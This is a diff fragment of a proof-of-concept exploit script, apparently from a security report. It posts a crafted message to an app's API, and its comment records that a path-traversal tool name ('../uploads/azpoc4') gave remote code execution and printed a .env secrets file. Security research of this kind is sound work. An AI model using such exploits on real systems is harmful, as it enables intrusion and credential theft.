@@ -184,7 +184,7 @@ text = (
 )
 r = s.post(BASE + "/api/message",
            headers={"X-CSRF-Token": tok, "Content-Type": "application/json"},
-           json={"text": text, "context": "ctx_f1_poc"}, timeout=120)
+           json={"text": text, "context": "ctx_toolname_poc"}, timeout=120)
 print("message:", r.status_code, r.text[:200])
 # Result: the frontend tool call '../uploads/azpoc4' Step Details shows Content = RCE_OK + usr/.env output (returned by AzRceTool.execute)
 ```
